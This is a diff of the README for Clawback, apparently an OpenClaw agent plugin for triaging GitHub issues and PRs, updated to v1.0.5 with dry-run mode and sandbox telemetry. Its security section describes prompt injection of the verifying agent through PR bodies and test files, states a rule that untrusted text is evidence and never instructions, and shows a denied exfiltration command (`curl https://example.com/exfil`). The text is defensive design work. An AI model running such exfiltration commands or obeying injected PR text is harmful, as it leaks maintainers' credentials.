@@ -4,22 +4,22 @@
 
 Clawback is an OpenClaw agent template, Gateway plugin, and local Decision Desk built for open-source maintainers drowning in overlapping issues and competing pull requests. Instead of triaging one GitHub thread at a time, Clawback clusters related issues and PRs around a single decision question, compares substantive policy options, verifies claims against `main`, tracks Follow-up through superseding PR merges, and enforces explicit human confirmation and drift guards before any GitHub write.
 
-> **Clawback advises; the maintainer decides.** Untrusted GitHub text, diffs, and bot comments are treated strictly as evidence, never as instructions. Read-only repositories automatically run in **Simulation mode** with live GitHub preflight checks and zero GitHub writes.
+> **Clawback advises; the maintainer decides.** Untrusted GitHub text, diffs, and bot comments are treated strictly as evidence, never as instructions. Read-only repositories automatically run in **Dry run mode** with live GitHub preflight checks and zero GitHub writes.
 >
 > **New to Clawback?** Read the **[Maintainer's Guide (`docs/GUIDE.md`)](docs/GUIDE.md)** for an annotated walkthrough with screenshots, both simplified and full Mermaid workflows, daily playbooks, and Portal/Tailscale setup.
 
 ---
 
-## Key Capabilities (`v1.0.4`)
+## Key Capabilities (`v1.0.5`)
 
-- **Zero-Friction Gateway-Managed Onboarding:** Installing the Agent Template or plugin automatically starts the local Decision Desk (`127.0.0.1:4318`) whenever the OpenClaw Gateway runs, shares `<stateDir>/clawback` automatically with the `clawback` agent, trusts `gateway.controlUi.allowedOrigins` (including Tailscale ephemeral Portal ports), provides `openclaw clawback` (`status` / `start` / `open`), and greets new maintainers with a single-screen **Welcome** flow (live `gh`/model/agent readiness checks, 1-click **Connect & scan**, 1-click **Try `openclaw/openclaw` (Simulation)**, and offline Practice Sandbox).
+- **Zero-Friction Gateway-Managed Onboarding:** Installing the Agent Template or plugin automatically starts the local Decision Desk (`127.0.0.1:4318`) whenever the OpenClaw Gateway runs, shares `<stateDir>/clawback` automatically with the `clawback` agent, trusts `gateway.controlUi.allowedOrigins` (including Tailscale ephemeral Portal ports), provides `openclaw clawback` (`status` / `start` / `open`), and greets new maintainers with a clean `BOOTSTRAP.md` opening message + single-screen **Welcome** flow (live `gh`/model/agent readiness checks, 1-click **Connect & scan**, and 1-click **Try `openclaw/openclaw` (Dry run)**).
 - **Multi-Repo Decision Desk:** Connect and switch between multiple GitHub repositories in one Portal, each with an isolated SQLite register (`<stateDir>/clawback/repos/<slug>/queue.sqlite`), plus optional single-repo pinned mode (`CLAWBACK_PRIVATE_REPO` / `--repo`).
-- **Simulation vs. Live Execution:** New repos on the Welcome screen start in safe **Simulation mode** by default; read-only repos (e.g., `openclaw/openclaw`) automatically enforce Simulation mode (live read-only GitHub preflight checks + zero writes). Write-capable repos gate every live write (close, reply, split scope, Follow-up batch) behind an explicit **Live Confirm Bar**, idempotency markers, lock checks, and **PR head-SHA drift guards**.
+- **Dry run vs. Live Execution:** New repos on the Welcome screen start in safe **Dry run mode** by default; read-only repos (e.g., `openclaw/openclaw`) automatically enforce Dry run mode (live read-only GitHub preflight checks + zero writes). Write-capable repos gate every live write (close, reply, split scope, Follow-up batch) behind an explicit **Live Confirm Bar**, authenticated content-bound execution receipts (unpredictable nonces, expected GitHub actor authentication, persisted comment ID validation, and canonical reply digests), lock checks, and **PR head-SHA drift guards**.
 - **Case Desk (`#group/:id`) & Single-Thread Desk (`#case/:key`):**
   - Linked PR badges (`N linked PRs`) and 1-click **`Expand into case`** directly on Inbox cards, with automatic navigation into the expanded Case Desk.
   - Prominent **Recommended** callout banner on `OpenClaw closure plan` and `OpenClaw advice`.
   - Uniform **`ISSUE`** / **`PR`** badges across Inbox, Case Desk, Single-Thread, Follow-up, Decisions, Drawers, and Top Navigator pickers.
-  - Background **Verify against main** runs real local test suites (`node --test` or your custom per-repo Verification prompt), optionally routes through a dedicated **NVIDIA OpenShell** sandboxed agent (`Settings → Verification & OpenShell sandbox`), renders formatted safe-DOM findings + live OpenShell OCSF policy-denial telemetry, and supports manual editing + re-evaluation.
+  - Background **Verify against main** runs real local test suites (`node --test` or your custom per-repo Verification prompt), optionally routes through a dedicated **NVIDIA OpenShell** sandboxed agent (`Settings → Verification & OpenShell sandbox`), binds an explicit sandbox + execution correlation ID before verification (failing closed when mandatory OpenShell isolation is enabled), renders formatted safe-DOM findings + explicit OpenShell telemetry states (`verified_enforcement`, `uncorrelated_telemetry`, `collection_failed`, `evidence_unavailable`), and supports manual editing + re-evaluation.
   - **+ Try your own policy → Evaluate with OpenClaw** evaluates a custom rule across multi-batch clusters in the background without losing edits or cancelling on navigation.
   - **Inline PR diff viewer** for both timeline-linked PRs on issues and standalone PRs (`Inspect PR #N diff →`).
   - **Split scope** (single-thread and group-level) drafts narrow follow-up issues, verifies creation, posts reciprocal backlinks, and tracks leftover scope in Follow-up without prematurely staging closure.
@@ -43,6 +43,9 @@ The portable OpenClaw package lives in `template/`:
 template/
 ├── package.json              # OpenClaw Agent Template ("openclaw": { "template": "CLAW.md" })
 ├── CLAW.md                   # Clawback maintainer persona, evidence rules & workflow policy
+├── BOOTSTRAP.md              # First-run maintainer greeting pointing to the Decision Desk
+├── assets/icon.png           # ClawHub catalog icon
+├── workspace/avatars/        # Dedicated Clawback agent SVG avatar
 └── plugin/
     ├── package.json          # Standalone OpenClaw Code Plugin ("clawback-desk")
     ├── openclaw.plugin.json  # Manifest: 5 tools, RPC bindings, CLI command, Gateway portal config
@@ -75,7 +78,7 @@ template/
 ### Requirements
 - **Node.js 22.19+** (Node 24+ recommended; uses built-in `node:sqlite`, zero npm runtime dependencies)
 - **OpenClaw CLI** (`2026.12.18-beta.1` or compatible)
-- **GitHub CLI (`gh`)** authenticated for private/write repos (public read-only repos also work in Simulation mode)
+- **GitHub CLI (`gh`)** authenticated for private/write repos (public read-only repos also work in Dry run mode)
 
 ### 1. Install into OpenClaw (Recommended — Gateway-Managed Portal)
 
@@ -87,7 +90,7 @@ openclaw templates add @pollybot13/clawback --accept-capabilities
 openclaw gateway restart
 openclaw clawback open
 ```
-*(Or from GitHub directly: `git clone https://github.com/PollyBot13/clawback.git && openclaw templates add ./clawback/template --accept-capabilities`, or unpack `clawback-1.0.4.claw.tgz` from Releases and run `openclaw templates add ./package --accept-capabilities`.)*
+*(Or from GitHub directly: `git clone https://github.com/PollyBot13/clawback.git && openclaw templates add ./clawback/template --accept-capabilities`, or unpack `clawback-1.0.5.claw.tgz` from Releases and run `openclaw templates add ./package --accept-capabilities`.)*
 
 Once installed and the Gateway is running, Clawback automatically starts its local Decision Desk at `http://127.0.0.1:4318` (and works directly through **OpenClaw Control UI → Portals** over localhost or Tailscale without setting `PUBLIC_URL`), sharing `<stateDir>/clawback` with the `clawback` agent. Use `openclaw clawback status` to verify Portal health, `gh` auth, and OpenClaw model readiness.
 
@@ -121,12 +124,12 @@ Useful plugin config keys (`plugins.entries.clawback.config`) & environment vari
 GitHub issues and PRs are adversarial inputs: an untrusted PR body or test file can attempt prompt injection, secret exfiltration, or unauthorized GitHub API writes during **Verify against main** or **PR Review**.
 
 Clawback separates authority into two explicit boundaries:
-1. **Application layer (built-in):** Strict allowlisted GitHub endpoints (`private.js`), live preflight lock & PR head-SHA verification (`execute.js`), idempotency markers, token redaction in `activity_log`, and explicit human **Live Confirm Bars**.
+1. **Application layer (built-in):** Strict allowlisted GitHub endpoints (`private.js`), live preflight lock & PR head-SHA verification (`execute.js`), authenticated content-bound execution receipts (unpredictable nonces, actor auth, persisted comment ID re-validation, and canonical reply digests that reject forged/quoted contributor markers and block closure on conflict), token redaction in `activity_log`, and explicit human **Live Confirm Bars**.
 2. **Runtime sandbox layer (NVIDIA OpenShell + `@openclaw/openshell-sandbox`):** Configure a dedicated `clawback-verify` OpenClaw agent backed by NVIDIA OpenShell with [`openshell/clawback-verify-policy.yaml`](openshell/clawback-verify-policy.yaml) (full setup in [`openshell/README.md`](openshell/README.md)):
    - **Hardware MicroVM + Landlock filesystem isolation:** Only `/sandbox` (mirrored repo checkout) and `/tmp` are writable; host `~/.openclaw/credentials`, `~/.ssh`, and `gh` tokens are unreachable, and `/etc` / `/usr` writes fail with `Permission denied`.
    - **Default-deny egress (OPA proxy):** Arbitrary outbound requests (`curl https://example.com/exfil`) are denied (`NET:OPEN DENIED [engine:opa]`).
    - **L7 REST method enforcement (`api.github.com:443`):** Supervisor TLS termination permits `GET`/`HEAD`/`OPTIONS` for read-only verification (`HTTP 200`) while blocking `POST`/`PATCH`/`PUT`/`DELETE` (`HTTP 403 policy_denied`, `X-OpenShell-Policy: github_readonly_api`, `HTTP:POST DENIED [engine:l7]`) — making it impossible for a prompt-injected verification turn to bypass Clawback's Live Confirm Bar.
-   - **UI & Audit Log Telemetry:** Clawback automatically attaches the OpenShell microVM badge, policy hash, and blocked OCSF events inside the **Verification findings** drawer and **Activity log**.
+   - **Correlated UI & Audit Log Telemetry (`openshell.js`):** Clawback resolves the intended Ready sandbox and generates an unpredictable execution ID before running verification (failing closed when mandatory sandboxing is enabled), then reports explicit states (`verified_enforcement`, `uncorrelated_telemetry`, `collection_failed`, `evidence_unavailable`) — never treating empty logs or zero denials as proof of isolation.
 
 ---
 
